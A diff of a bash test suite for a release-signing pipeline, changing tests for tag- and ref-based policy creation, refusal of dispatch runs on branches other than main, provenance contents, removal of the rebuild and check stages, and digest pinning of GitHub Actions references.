@@ -1441,7 +1646,11 @@ for t in v0.3.0-RC1 v0.3.0-rc v0.3.0-rc1x v0.3.0-rc.1 v0.3.0rc1 v0.3.0-rc1-rc1 v
   expect_ok "002-AC2/rc: policy make --ref refs/tags/$t takes the tag as given" policy make --template "$work/template.json" --ref "refs/tags/$t" --out "$work/policy-nm.json"
 done
 rc=0; run policy make --template "$work/template.json" --tag v0.3.0-rc1 --out "$work/policy-rc.json" || rc=$?
-[ "$rc" = 0 ] && python3 -c 'import json,sys; p=json.load(open(sys.argv[1])); sys.exit(0 if p["tag"]=="v0.3.0-rc1" and p["ref"]=="refs/tags/v0.3.0-rc1" and not p.get("dry_run") and p["stages"]==["build","sign","rebuild","check","release"] and len(p["release_key"]["key_id"])==64 else 1)' "$work/policy-rc.json" && ok "002-AC2/rc: policy make --tag v0.3.0-rc1 carries the FULL tag and ref, the five stages and the release key" || bad "002-AC2/rc: policy for v0.3.0-rc1 (exit $rc)"
+[ "$rc" = 0 ] \
+  && polcheck "$work/policy-rc.json" 'tag="v0.3.0-rc1"' 'ref="refs/tags/v0.3.0-rc1"' \
+    'stages=["build","sign","release"]' \
+  && ok "002-AC2/rc: policy make --tag v0.3.0-rc1 carries the FULL tag and ref, the three stages and the release key" \
+  || bad "002-AC2/rc: policy for v0.3.0-rc1 (exit $rc)"
 rc=0; run policy make --template "$work/template.json" --ref refs/tags/v0.3.0-rc1 --out "$work/policy-rc-ref.json" || rc=$?
 [ "$rc" = 0 ] && cmp -s "$work/policy-rc.json" "$work/policy-rc-ref.json" && ok "002-AC2/rc: policy make --ref refs/tags/v0.3.0-rc1 is the same policy as --tag v0.3.0-rc1" || bad "002-AC2/rc: --ref rc differs from --tag rc (exit $rc)"
 expect_refuse "002-AC2/rc: the snapshot version in the rc grammar (v0.0.0-rc1) has no policy" "snapshot" policy make --template "$work/template.json" --tag v0.0.0-rc1 --out "$work/policy-bad.json"
@@ -1458,30 +1667,107 @@ GITHUB_REF=refs/pull/1/merge GITHUB_EVENT_NAME=workflow_dispatch expect_refuse "
 GITHUB_REF= GITHUB_EVENT_NAME=workflow_dispatch expect_refuse "001-AC2 workflow_dispatch with an EMPTY ref is refused" "tag" $(TPR build_coll evempty)
 GITHUB_REF=main GITHUB_EVENT_NAME=workflow_dispatch expect_refuse "001-AC2 workflow_dispatch with a ref that is not fully qualified (main) is refused" "tag" $(TPR build_coll evbare)
 GITHUB_REF=refs/heads/x GITHUB_EVENT_NAME= expect_refuse "001-AC2 an empty event name on a branch is refused" "tag" $(TPR build_coll evnone)
-GITHUB_REF=refs/heads/hostile-proof/x GITHUB_EVENT_NAME=workflow_dispatch expect_ok "001-AC2 DRY RUN: workflow_dispatch on a branch makes the policy for that ref and signs" $(TPR build_coll_dry br1)
-python3 - "$work/sd/br1" <<'PY' 2> /dev/null && ok "001-AC2 DRY RUN: the provenance says dryRun true and DRY-RUN sits beside it" || bad "001-AC2 DRY RUN: marker or dryRun flag missing"
-import base64, json, os, sys
-d = sys.argv[1]; assert os.path.exists(os.path.join(d, "DRY-RUN"))
-st = json.loads(base64.b64decode(json.load(open(os.path.join(d, "provenance.json")))["payload"]))
-assert st["predicate"].get("dryRun") is True, st["predicate"]
-PY
 GITHUB_REF=refs/tags/v0.3.0 GITHUB_EVENT_NAME=push expect_ok "001-AC2 production: refs/tags/v0.3.0 on a push" $(TPR build_coll tagok)
 GITHUB_REF=refs/tags/v0.3.0 GITHUB_EVENT_NAME=workflow_dispatch expect_refuse "001-AC2 step-8 SF-4: a workflow_dispatch on the exact tag is NOT a production run: refused, and KMS is not asked to sign" "workflow_dispatch|!digest|!signature" $(TPR build_coll tagdisp)
-[ ! -e "$work/sd/tagok/DRY-RUN" ] && [ ! -e "$work/sd/tagdisp/DRY-RUN" ] && ok "001-AC2 production output carries no DRY-RUN marker" || bad "001-AC2 a production sign wrote a DRY-RUN marker"
-python3 - "$work/sd/tagok" <<'PY' 2> /dev/null && ok "001-AC2 production provenance has no dryRun flag" || bad "001-AC2 production provenance carries dryRun"
+# the start comes from the environment: a pushed tag (RELEASE_TAG is that tag) or a dispatch on main (RELEASE_TAG is the
+# tag to make);
+# any other combination is refused before KMS is asked to sign, and there is no dry run
+GITHUB_REF=refs/heads/main GITHUB_EVENT_NAME=workflow_dispatch RELEASE_TAG=v0.3.0 expect_ok \
+  "001-AC2 a dispatch on main with RELEASE_TAG (the hotfix start) makes the policy and signs" \
+  $(TPR build_coll_main main1)
+python3 - "$work/sd/main1" <<'PY' 2> /dev/null \
+  && ok \
+    "001-AC2 the provenance of a dispatch on main names the ref main and carries no dryRun and no DRY-RUN file" \
+  || bad "001-AC2 the provenance of a dispatch on main is a dry run or names another ref"
+import base64, json, os, sys
+d = sys.argv[1]; assert not os.path.exists(os.path.join(d, "DRY-RUN"))
+st = json.loads(base64.b64decode(json.load(open(os.path.join(d, "provenance.json")))["payload"]))
+assert st["predicate"]["buildDefinition"]["externalParameters"]["ref"] == "refs/heads/main", st["predicate"]
+assert "dryRun" not in st["predicate"], st["predicate"]
+PY
+python3 - "$work/sd/main1" <<'PY' 2> /dev/null \
+  && ok "R7 the provenance of the hotfix start (a dispatch on main) names its source git+https://github.com/fosterstack/cache@refs/tags/v0.3.0, the tag of the policy, and keeps the run's own ref refs/heads/main" \
+  || bad "R7 the provenance of the hotfix start names another source uri than the tag of the policy"
 import base64, json, os, sys
 st = json.loads(base64.b64decode(json.load(open(os.path.join(sys.argv[1], "provenance.json")))["payload"]))
-assert not st["predicate"].get("dryRun"), st["predicate"]
+bd = st["predicate"]["buildDefinition"]
+assert bd["resolvedDependencies"][0]["uri"] == "git+https://github.com/fosterstack/cache@refs/tags/v0.3.0", bd["resolvedDependencies"]
+assert bd["externalParameters"]["ref"] == "refs/heads/main", bd["externalParameters"]
 PY
-rc=0; run policy make --template "$work/template.json" --ref refs/heads/hostile-proof/x --out "$work/policy-br.json" || rc=$?
-[ "$rc" = 0 ] && python3 -c 'import json,sys; p=json.load(open(sys.argv[1])); sys.exit(0 if p.get("dry_run") is True and p["ref"]=="refs/heads/hostile-proof/x" and p["tag"]=="" else 1)' "$work/policy-br.json" && ok "002-AC2 policy make --ref <branch> makes a dry_run policy for that ref and no tag" || bad "002-AC2 policy make --ref <branch> (exit $rc)"
+GITHUB_REF=refs/heads/hostile-proof/x GITHUB_EVENT_NAME=workflow_dispatch RELEASE_TAG=v0.3.0 expect_refuse \
+  "001-AC2 a dispatch on a branch other than main is refused: there is no dry run" "" $(TPR build_coll_branch brx)
+GITHUB_REF=refs/heads/main GITHUB_EVENT_NAME=push RELEASE_TAG=v0.3.0 expect_refuse "001-AC2 a push on main is refused" \
+  "" $(TPR build_coll_main pushmain)
+GITHUB_REF=refs/tags/v0.3.0 GITHUB_EVENT_NAME=push RELEASE_TAG= expect_refuse \
+  "001-AC2 a pushed tag with no RELEASE_TAG is refused" "" $(TPR build_coll tt-none)
+for t in v0.3.1 0.3.0 v0.3 v0.3.0x V0.3.0; do
+  GITHUB_REF=refs/tags/v0.3.0 GITHUB_EVENT_NAME=push RELEASE_TAG="$t" expect_refuse \
+    "001-AC2 a pushed tag v0.3.0 with RELEASE_TAG '$t' is refused: it is not the pushed tag" "" \
+    $(TPR build_coll tt-${#t}-$RANDOM)
+done
+GITHUB_REF=refs/heads/main GITHUB_EVENT_NAME=workflow_dispatch RELEASE_TAG= expect_refuse \
+  "001-AC2 a dispatch on main with no RELEASE_TAG is refused" "" $(TPR build_coll_main dm-none)
+for t in 0.3.0 v0.3 v0.3.0x V0.3.0; do
+  GITHUB_REF=refs/heads/main GITHUB_EVENT_NAME=workflow_dispatch RELEASE_TAG="$t" expect_refuse \
+    "001-AC2 a dispatch on main with the malformed RELEASE_TAG '$t' is refused" "" \
+    $(TPR build_coll_main dm-${#t}-$RANDOM)
+done
+GITHUB_REF=refs/heads/main GITHUB_EVENT_NAME=workflow_dispatch RELEASE_TAG=v10.20.30 expect_ok \
+  "CD sign: a dispatch on main with RELEASE_TAG v10.20.30 makes the policy and signs" $(TPR build_coll_main cd-tag-ok)
+GITHUB_REF=refs/heads/main GITHUB_EVENT_NAME=workflow_dispatch RELEASE_TAG=v0.0.0 expect_refuse \
+  "CD sign: RELEASE_TAG v0.0.0 is the snapshot version and has no policy" "snapshot" $(TPR build_coll_main cd-tag-snap)
+CD_TAG_UNI=$(python3 -c 'print("v\u0660.3.0")'); CD_TAG_FULL=$(python3 -c 'print("v\uff10.3.0")')
+for t in v00.3.0 v0.03.0 v0.3.00 v0.3 v0.3.0.1 vv0.3.0 v0.3.0-rc1 v0..0 v.3.0 v0.3. v-1.3.0 0.3.0 \
+         "$CD_TAG_UNI" "$CD_TAG_FULL"; do
+  GITHUB_REF=refs/heads/main GITHUB_EVENT_NAME=workflow_dispatch RELEASE_TAG="$t" expect_refuse \
+    "CD sign: RELEASE_TAG '$t' is refused: it is not a release tag vX.Y.Z" "sign|is not a release tag vx.y.z" \
+    $(TPR build_coll_main cd-tagbad-${#t}-$RANDOM)
+done
 for r in refs/tags/ refs/heads/ refs/pull/1/merge x; do
-  expect_refuse "002-AC2 policy make --ref $r is refused" "tag" policy make --template "$work/template.json" --ref "$r" --out "$work/policy-bad.json"
+  expect_refuse "002-AC2 policy make --ref $r is refused" "policy" policy make --template "$work/template.json" --ref \
+    "$r" --out "$work/policy-bad.json"
 done
 rc=0; run policy make --template "$work/template.json" --ref refs/tags/v0.3.0 --out "$work/policy-reftag.json" || rc=$?
 [ "$rc" = 0 ] && cmp -s "$work/policy.json" "$work/policy-reftag.json" && ok "002-AC2 policy make --ref refs/tags/v0.3.0 is the same policy as --tag v0.3.0" || bad "002-AC2 --ref on the exact tag differs from --tag (exit $rc)"
-expect_ok     "002-AC2 the dry-run policy accepts Sign's record at the dry-run ref (the positive control passes)" verify --policy "$work/policy-br.json" --stage sign $(rec sign_br)
-expect_refuse "002-AC2 RELEASE'S TAG-PINNED POLICY REFUSES a Sign record whose SAN ref is a branch: a dry run can never be accepted" "refs/heads/hostile-proof/x" verify $(V) --stage sign $(rec sign_br)
+# a policy is never a dry run. --tag with --ref names the ref the run is on: the tag's own ref, or main (the hotfix
+# start)
+rc=0
+run policy make --template "$work/template.json" --tag v0.3.0 --ref refs/tags/v0.3.0 --out "$work/policy-both.json" \
+  || rc=$?
+[ "$rc" = 0 ] \
+  && cmp -s "$work/policy.json" "$work/policy-both.json" \
+  && ok "002-AC2 policy make --tag v0.3.0 --ref refs/tags/v0.3.0 is the same policy as --tag v0.3.0" \
+  || bad "002-AC2 --tag with its own ref differs from --tag (exit $rc: $(head -c 200 "$work/err" | tr '\n' ' '))"
+rc=0
+run policy make --template "$work/template.json" --tag v0.3.0 --ref refs/heads/main --out "$work/policy-main.json" \
+  || rc=$?
+[ "$rc" = 0 ] \
+  && polcheck "$work/policy-main.json" 'tag="v0.3.0"' 'ref="refs/heads/main"' 'stages=["build","sign","release"]' \
+  && ok "002-AC2 policy make --tag v0.3.0 --ref refs/heads/main names the tag and the ref main, and is no dry run" \
+  || bad \
+    "002-AC2 the policy for --tag v0.3.0 --ref refs/heads/main (exit $rc: $(head -c 200 "$work/err" | tr '\n' ' '))"
+for r in refs/heads/develop refs/heads/hostile-proof/x refs/heads/main2 refs/heads/Main refs/tags/v0.3.1 \
+  refs/tags/v0.3.0-rc1 refs/tags/ refs/heads/ refs/pull/1/merge main v0.3.0
+do
+  expect_refuse \
+    "002-AC2 policy make --tag v0.3.0 --ref $r is refused: the ref is exactly refs/tags/v0.3.0 or refs/heads/main" \
+    "policy" policy make --template "$work/template.json" --tag v0.3.0 --ref "$r" --out "$work/policy-bad.json"
+done
+for r in refs/heads/main refs/heads/hostile-proof/x; do
+  expect_refuse "002-AC2 policy make --ref $r alone is refused: a policy is never a dry run" "policy" policy make \
+    --template "$work/template.json" --ref "$r" --out "$work/policy-bad.json"
+done
+expect_refuse "002-AC2 the snapshot version has no policy on main either" "snapshot" policy make --template \
+  "$work/template.json" --tag v0.0.0 --ref refs/heads/main --out "$work/policy-bad.json"
+[ ! -e "$work/policy-bad.json" ] \
+  && ok "002-AC2 a refused policy leaves no policy file" \
+  || bad "002-AC2 a policy file exists after a refused make"
+expect_ok \
+  "002-AC2 the policy of a dispatch on main accepts Sign's record at refs/heads/main (the positive control passes)" \
+  verify --policy "$work/policy-main.json" --stage sign $(rec sign_br)
+expect_refuse \
+  "002-AC2 RELEASE'S TAG-PINNED POLICY REFUSES a Sign record whose ref is a branch: only main's policy accepts it" \
+  "refs/heads/main" verify $(V) --stage sign $(rec sign_br)
 expect_refuse "002-AC2 round 5 B2a: a BRANCH named like the tag (refs/heads/v0.3.0) is refused by the tag policy (the ref is compared whole, not by its last segment)" "refs/heads/v0.3.0" verify $(V) --stage sign $(rec sign_brtag)
 expect_refuse "002-AC2 round 5 B2a: refs/heads/release/v0.3 is refused" "refs/heads/release/v0.3" verify $(V) --stage sign $(rec sign_brrel)
 expect_refuse "Q2b 002-AC2 round 5 B2a: the run's ref is the tag but the calling workflow's ref is the BRANCH refs/heads/v0.3.0: refused" "workflow|refs/heads/v0.3.0" verify $(V) --stage sign $(rec sign_cfg_brtag)
@@ -1499,118 +1785,68 @@ cp "$work/build_coll.json" "$work/ldir/build-collection.json"; cp "$work/build_c
 cp "$work/build_coll.json" "$work/ldir2/x.local.json"
 expect_refuse "WM a directory handed to a verifier that holds a *.local.json is refused (an unsigned local record must never sit beside a trusted one)" "local.json" verify $(V) --stage build --record "$work/ldir/build-collection.json"
 expect_refuse "WM a record that is itself named *.local.json is refused, signed or not" "local.json" verify $(V) --stage build --record "$work/ldir2/x.local.json"
-expect_refuse "WM stage-start refuses a directory with a *.local.json too" "local.json" $(ST rebuild build) --record "$work/ldir/build-collection.json" --digests "$work/digests.json"
+expect_refuse "WM stage-start refuses a directory with a *.local.json too" "local.json" $(ST sign build) --record \
+  "$work/ldir/build-collection.json" --digests "$work/digests.json"
 rm -rf "$work/ldir" "$work/ldir2"
-expect_refuse "002-AC2 round 5 B2b: a Sign record whose predicate says dryRun true is refused under the TAG policy even though its SAN ref is the tag" "dry" verify $(V) --stage sign $(rec sign_flag_tag)
-expect_refuse "003-AC1 round 5 B2b: release <- sign with a dryRun-true record at the tag is refused: names sign and dry" "sign|dry" $(ST release sign) $(rec sign_flag_tag) --digests "$work/digests.json"
-expect_refuse "003-AC1 round 5 B2b: stage-start refuses a dry_run POLICY (release <- sign, a dry record): names dry" "dry" stage-start --stage release --previous sign --policy "$work/policy-br.json" $(rec sign_br) --digests "$work/digests.json"
-expect_refuse "003-AC1 round 5 B2b: stage-start refuses a dry_run policy for every stage (rebuild <- build)" "dry" stage-start --stage rebuild --previous build --policy "$work/policy-br.json" $(rec build_coll) --digests "$work/digests.json"
-expect_refuse "002-AC2 round 5 B2b: verify with a dry_run policy is for stage sign ONLY (stage build is refused)" "dry" verify --policy "$work/policy-br.json" --stage build $(rec build_coll)
-expect_refuse "002-AC2 round 5 B2b: verify with a dry_run policy is for stage sign ONLY (stage release is refused)" "dry" verify --policy "$work/policy-br.json" --stage release $(rec release_policy)
-expect_refuse "003-AC1 release <- sign with a dry-run record is refused: names sign and the branch ref" "sign|refs/heads/hostile-proof/x" $(ST release sign) $(rec sign_br) --digests "$work/digests.json"
-DSC() { echo sign --check --items "$work/items.json" --build-record "$work/$1.json" --policy "$work/policy-br.json" --digests "$work/$2.json" --out "$work/sd/$3"; }
-GITHUB_REF=refs/heads/hostile-proof/x GITHUB_EVENT_NAME=workflow_dispatch expect_refuse "001-AC5 sign --check --policy <dry policy>: digests Build did not attest are refused 'digest', not 'dry'" "digest|!dry" $(DSC build_coll_dry digests-other dsc1)
-GITHUB_REF=refs/heads/hostile-proof/x GITHUB_EVENT_NAME=workflow_dispatch expect_refuse "001-AC5 sign --check --policy <dry policy>: malformed digests Build attested are refused 'format', not 'dry'" "format|!dry" $(DSC build_coll_badval_dry digests-badval dsc2)
-GITHUB_REF=refs/heads/hostile-proof/x GITHUB_EVENT_NAME=workflow_dispatch expect_ok "001-AC5 sign --check --policy <dry policy>: valid digests Build attested are accepted (so the two refusals above are about the digests)" $(DSC build_coll_dry digests dsc3)
+expect_refuse "003-AC1 release <- sign with a dry-run record is refused: names sign and the branch ref" \
+  "sign|refs/heads/main" $(ST release sign) $(rec sign_br) --digests "$work/digests.json"
+
+# the stages and subcommands of the old Rebuild and Check are gone
+for c in check-list apk-compare rc-proof; do
+  rc=0; run "$c" --help || rc=$?
+  if [ "$rc" = 2 ]
+  then ok "REL-017 $c is no subcommand any more (usage error)"
+  else bad "REL-017 $c --help must exit 2, got $rc"
+  fi
+done
+for st in rebuild check; do
+  rc=0
+  run sign-records --stage "$st" --template "$work/template.json" --digests "$work/digests.json" --out \
+    "$work/sd/srx-$st" --record-dir "$work/nodir" \
+    || rc=$?
+  if [ "$rc" = 2 ]
+  then ok "REL-017 sign-records --stage $st is a usage error: the stages are build, sign and release only"
+  else bad "REL-017 sign-records --stage $st must exit 2, got $rc"
+  fi
+done
+rc=0
+run sign-records --stage build --template "$work/template.json" --digests "$work/digests.json" --out \
+  "$work/sd/srx-exp" --record-dir "$work/nodir" --expect-digests "$work/digests.json" \
+  || rc=$?
+if [ "$rc" = 2 ]
+then ok "REL-017 sign-records has no --expect-digests (usage error)"
+else bad "REL-017 sign-records --expect-digests must exit 2, got $rc"
+fi
 
 # ---- REQ-CHAIN-003-AC1: each stage verifies the one before it, with the cause named ------------------------------------
-expect_ok     "003-AC1 rebuild <- build: a valid record about exactly the given digests lets the stage start" $(ST rebuild build) $(rec build_coll) --digests "$work/digests.json"
-expect_ok     "003-AC1 check <- build: the same for Check" $(ST check build) $(rec build_coll) --digests "$work/digests.json"
+expect_refuse "REL-017-AC12 rebuild <- build: rebuild is no stage that starts from Build's record (the release policy has none)" "rebuild|stage" stage-start --stage rebuild --previous build --policy "$work/policy.json" $(rec build_coll) --digests "$work/digests.json"
+expect_refuse "003-AC1 check <- build: check is no stage" "check|stage" $(ST check build) $(rec build_coll) --digests \
+  "$work/digests.json"
 expect_ok     "003-AC1 release <- sign: provenance with its Rekor entry lets Release start" $(ST release sign) $(rec sign_prov) --digests "$work/digests.json"
 expect_refuse "003-AC1 release <- sign with a SUPERSET of the provenance's subjects is refused" "sign|digest" $(ST release sign) $(rec sign_prov) --digests "$work/digests-extra.json"
 expect_refuse "003-AC1 release <- sign with a SUBSET of the provenance's subjects is refused" "sign|digest" $(ST release sign) $(rec sign_prov) --digests "$work/digests-subset.json"
-expect_ok     "003-AC1 release <- rebuild" $(ST release rebuild) $(rec rebuild_coll) --digests "$work/digests.json"
-expect_ok     "003-AC1 release <- check" $(ST release check) $(rec check_coll) --digests "$work/digests.json"
-expect_refuse "003-AC1 other digests: names build and the digest cause" "build|digest" $(ST rebuild build) $(rec build_coll) --digests "$work/digests-other.json"
-expect_refuse "003-AC1 a SUBSET of the record's digests is refused" "build|digest" $(ST rebuild build) $(rec build_coll) --digests "$work/digests-subset.json"
-expect_refuse "003-AC1 a SUPERSET of the record's digests is refused" "build|digest" $(ST rebuild build) $(rec build_coll) --digests "$work/digests-extra.json"
-expect_refuse "003-AC1 a record with more subjects than the given list is refused" "build|digest" $(ST rebuild build) $(rec build_coll_plus) --digests "$work/digests.json"
-expect_refuse "003-AC1 an unsigned record: names build and signature" "build|signature" $(ST rebuild build) $(rec build_coll_unsigned) --digests "$work/digests.json"
-expect_refuse "003-AC1 tamper through stage-start: payload changed after signing" "build|signature" $(ST rebuild build) $(rec build_coll_tampered) --digests "$work/digests.json"
-expect_refuse "003-AC1 no record: names build and missing" "build|missing" $(ST rebuild build) --record "$work/does-not-exist.json" --digests "$work/digests.json"
+expect_refuse "REL-017-AC12 release <- rebuild: Release starts from build, sign and check, \
+never from a Rebuild record" \
+  "rebuild|stage" $(ST release rebuild) $(rec rebuild_coll) --digests "$work/digests.json"
+expect_refuse "003-AC1 release <- check: check is no stage" "check|stage" $(ST release check) $(rec check_coll) \
+  --digests "$work/digests.json"
+expect_refuse "003-AC1 other digests: names build and the digest cause" "build|digest" $(ST sign build) \
+  $(rec build_coll) --digests "$work/digests-other.json"
+expect_refuse "003-AC1 a SUBSET of the record's digests is refused" "build|digest" $(ST sign build) $(rec build_coll) \
+  --digests "$work/digests-subset.json"
+expect_refuse "003-AC1 a SUPERSET of the record's digests is refused" "build|digest" $(ST sign build) \
+  $(rec build_coll) --digests "$work/digests-extra.json"
+expect_refuse "003-AC1 a record with more subjects than the given list is refused" "build|digest" $(ST sign build) \
+  $(rec build_coll_plus) --digests "$work/digests.json"
+expect_refuse "003-AC1 an unsigned record: names build and signature" "build|signature" $(ST sign build) \
+  $(rec build_coll_unsigned) --digests "$work/digests.json"
+expect_refuse "003-AC1 tamper through stage-start: payload changed after signing" "build|signature" $(ST sign build) \
+  $(rec build_coll_tampered) --digests "$work/digests.json"
+expect_refuse "003-AC1 no record: names build and missing" "build|missing" $(ST sign build) --record \
+  "$work/does-not-exist.json" --digests "$work/digests.json"
 expect_refuse "003-AC1 replay: release <- sign with the provenance of OLD digests is refused as a digest mismatch" "sign|digest" $(ST release sign) $(rec sign_otherdigests) --digests "$work/digests.json"
-expect_refuse "003-AC1 release <- check with other digests" "check|digest" $(ST release check) $(rec check_coll) --digests "$work/digests-other.json"
-expect_refuse "003-AC1 release <- rebuild whose digests differ from Build's: names rebuild" "rebuild|digest" $(ST release rebuild) $(rec rebuild_coll_other) --digests "$work/digests.json"
-
-# ---- REQ-CHAIN-003-AC4: every action reference is a listed full digest -------------------------------------------------
-a40=$(printf 'a%.0s' $(seq 40)); b40=$(printf 'b%.0s' $(seq 40)); i64=$(printf '1%.0s' $(seq 64)); j64=$(printf '2%.0s' $(seq 64))
-cat > "$work/allowed.json" <<EOF
-{"actions":["actions/checkout@$a40","actions/cache/restore@$a40","fosterstack/cache/.github/workflows/lib.yml@$b40"],"images":["ghcr.io/fosterstack/runner@sha256:$i64","postgres@sha256:$i64"],"local":[".github/workflows/stage-sign.yml"]}
-EOF
-echo '{"actions":[],"images":[],"local":[]}' > "$work/allowed-empty.json"
-w() { printf 'name: t\non: workflow_call\njobs:\n%b' "$2" > "$work/$1.yml"; }
-w w_good    "  j:\n    runs-on: ubuntu-24.04\n    container: ghcr.io/fosterstack/runner@sha256:$i64\n    services:\n      db:\n        image: postgres@sha256:$i64\n    steps:\n      - uses: actions/checkout@$a40 # v7.0.1\n      - uses: actions/cache/restore@$a40\n"
-w w_unl     "  j:\n    runs-on: ubuntu-24.04\n    steps:\n      - uses: actions/upload-artifact@$a40 # v7\n"
-w w_tag     "  j:\n    runs-on: ubuntu-24.04\n    steps:\n      - uses: actions/checkout@v4\n"
-w w_branch  "  j:\n    runs-on: ubuntu-24.04\n    steps:\n      - uses: actions/checkout@main\n"
-w w_otherd  "  j:\n    runs-on: ubuntu-24.04\n    steps:\n      - uses: actions/checkout@$b40\n"
-w w_short   "  j:\n    runs-on: ubuntu-24.04\n    steps:\n      - uses: actions/checkout@aaaaaaa\n"
-w w_upper   "  j:\n    runs-on: ubuntu-24.04\n    steps:\n      - uses: actions/checkout@$(printf 'A%.0s' $(seq 40))\n"
-w w_sub     "  j:\n    runs-on: ubuntu-24.04\n    steps:\n      - uses: actions/cache/save@$a40\n"
-w w_expr    "  j:\n    runs-on: ubuntu-24.04\n    steps:\n      - uses: actions/checkout@\${{ inputs.ref }}\n"
-w w_exprname "  j:\n    runs-on: ubuntu-24.04\n    steps:\n      - uses: \${{ inputs.action }}@$a40\n"
-w w_jobreuse "  j:\n    uses: fosterstack/cache/.github/workflows/other.yml@$b40\n"
-w w_jobreuseok "  j:\n    uses: fosterstack/cache/.github/workflows/lib.yml@$b40\n"
-w w_jobreusemain "  j:\n    uses: fosterstack/cache/.github/workflows/lib.yml@main\n"
-w w_cont    "  j:\n    runs-on: ubuntu-24.04\n    container: ghcr.io/fosterstack/runner:latest\n    steps:\n      - run: true\n"
-w w_contmap "  j:\n    runs-on: ubuntu-24.04\n    container:\n      image: ghcr.io/fosterstack/runner:latest\n    steps:\n      - run: true\n"
-w w_contmapok "  j:\n    runs-on: ubuntu-24.04\n    container:\n      image: ghcr.io/fosterstack/runner@sha256:$i64\n    steps:\n      - run: true\n"
-w w_contd   "  j:\n    runs-on: ubuntu-24.04\n    container: ghcr.io/fosterstack/runner@sha256:$j64\n    steps:\n      - run: true\n"
-w w_svc     "  j:\n    runs-on: ubuntu-24.04\n    services:\n      db:\n        image: postgres:latest\n    steps:\n      - run: true\n"
-w w_svcd    "  j:\n    runs-on: ubuntu-24.04\n    services:\n      db:\n        image: postgres@sha256:$j64\n    steps:\n      - run: true\n"
-w w_docker  "  j:\n    runs-on: ubuntu-24.04\n    steps:\n      - uses: docker://alpine:3.20\n"
-w w_dockerd "  j:\n    runs-on: ubuntu-24.04\n    steps:\n      - uses: docker://postgres@sha256:$i64\n"
-w w_dockerun "  j:\n    runs-on: ubuntu-24.04\n    steps:\n      - uses: docker://alpine@sha256:$j64\n"
-w w_local   "  j:\n    uses: ./.github/workflows/stage-sign.yml\n"
-w w_localbad "  j:\n    uses: ./.github/workflows/stage-build.yml\n"
-w w_localstep "  j:\n    runs-on: ubuntu-24.04\n    steps:\n      - uses: ./.github/actions/thing\n"
-cat > "$work/action-good.yml" <<EOF
-name: composite
-runs:
-  using: composite
-  steps:
-    - uses: actions/checkout@$a40
-    - run: true
-      shell: bash
-EOF
-sed "s/actions\/checkout@$a40/actions\/checkout@v4/" "$work/action-good.yml" > "$work/action-tag.yml"
-w w_contexpr "  j:\n    runs-on: ubuntu-24.04\n    container: \${{ inputs.image }}\n    steps:\n      - run: true\n"
-w w_svcexpr  "  j:\n    runs-on: ubuntu-24.04\n    services:\n      db:\n        image: \${{ inputs.db }}\n    steps:\n      - run: true\n"
-w w_localcomp "  j:\n    runs-on: ubuntu-24.04\n    steps:\n      - uses: ./.github/actions/thing\n"
-mkdir -p "$work/tree/.github/actions/thing" "$work/tree/.github/actions/clean"
-printf 'name: thing\nruns:\n  using: composite\n  steps:\n    - uses: actions/setup-node@v4\n    - run: true\n      shell: bash\n' > "$work/tree/.github/actions/thing/action.yml"
-printf 'name: clean\nruns:\n  using: composite\n  steps:\n    - uses: actions/checkout@%s\n' "$a40" > "$work/tree/.github/actions/clean/action.yml"
-echo '{"actions":["actions/checkout@'$a40'"],"images":[],"local":[".github/actions/thing",".github/actions/clean"]}' > "$work/allowed-local.json"
-w w_dig63   "  j:\n    runs-on: ubuntu-24.04\n    container: ghcr.io/fosterstack/runner@sha256:$(printf '1%.0s' $(seq 63))\n    steps:\n      - run: true\n"
-w w_digup   "  j:\n    runs-on: ubuntu-24.04\n    container: ghcr.io/fosterstack/runner@sha256:$(printf 'A%.0s' $(seq 64))\n    steps:\n      - run: true\n"
-w w_tagdig  "  j:\n    runs-on: ubuntu-24.04\n    services:\n      db:\n        image: postgres:16@sha256:$i64\n    steps:\n      - run: true\n"
-printf 'name: dockeraction\nruns:\n  using: docker\n  image: docker://alpine:3.20\n' > "$work/action-docker.yml"
-printf 'name: dockeraction2\nruns:\n  using: docker\n  image: Dockerfile\n' > "$work/action-dockerfile.yml"
-A() { echo actions "$work/$1.yml" --allowed "$work/${2:-allowed}.json"; }
-expect_ok     "003-AC4 a file whose references (steps, container, services) are all listed digests is accepted" $(A w_good)
-expect_ok     "003-AC4 a job-level reusable call listed by digest is accepted" $(A w_jobreuseok)
-expect_ok     "003-AC4 a container mapping form listed by digest is accepted" $(A w_contmapok)
-expect_ok     "003-AC4 a docker:// reference listed by digest is accepted" $(A w_dockerd)
-expect_ok     "003-AC4 a local reusable call named by path in the list is accepted" $(A w_local)
-expect_ok     "003-AC4 a composite action.yml whose steps are all listed is accepted" $(A action-good)
-for c in w_unl:upload-artifact w_tag:checkout@v4 w_branch:checkout@main w_otherd:checkout w_short:aaaaaaa w_upper:checkout w_sub:cache/save \
-         w_expr:inputs.ref w_exprname:inputs.action w_jobreuse:other.yml w_jobreusemain:lib.yml@main w_cont:runner:latest w_contmap:runner:latest \
-         w_dig63:runner@sha256 w_digup:runner@sha256 w_tagdig:postgres:16 action-docker:alpine action-dockerfile:dockerfile w_contd:runner w_svc:postgres:latest w_svcd:postgres w_docker:alpine w_dockerun:alpine w_localbad:stage-build.yml w_localstep:thing action-tag:checkout@v4; do
-  expect_refuse "003-AC4 ${c%%:*} is rejected and named" "${c#*:}" $(A "${c%%:*}")
-done
-expect_refuse "003-AC4 a container given as an expression is rejected" "inputs.image" $(A w_contexpr)
-expect_refuse "003-AC4 a services image given as an expression is rejected" "inputs.db" $(A w_svcexpr)
-expect_refuse "003-AC4 a listed local composite action is followed: the unlisted action inside it is rejected and named" "setup-node" actions "$work/w_localcomp.yml" --allowed "$work/allowed-local.json" --root "$work/tree"
-printf 'name: t\non: workflow_call\njobs:\n  j:\n    runs-on: ubuntu-24.04\n    steps:\n      - uses: ./.github/actions/clean\n' > "$work/w_localclean.yml"
-expect_ok     "003-AC4 a listed local composite action whose own steps are all listed is accepted" actions "$work/w_localclean.yml" --allowed "$work/allowed-local.json" --root "$work/tree"
-expect_refuse "003-AC4 an empty allowed list rejects even the good file" "checkout" $(A w_good allowed-empty)
-python3 - "$root" 2> /dev/null <<'PY' && ok "003-AC4 .github/policy/allowed-actions.json exists, non-empty, digest-only" || bad "003-AC4 committed allowed-actions.json missing, empty or not digest-only"
-import json, re, sys
-a = json.load(open(sys.argv[1] + "/.github/policy/allowed-actions.json"))
-assert len(a["actions"]) > 0, "no actions listed"
-assert all(re.fullmatch(r"[^@\s]+@[0-9a-f]{40}", x) for x in a["actions"]), a["actions"]
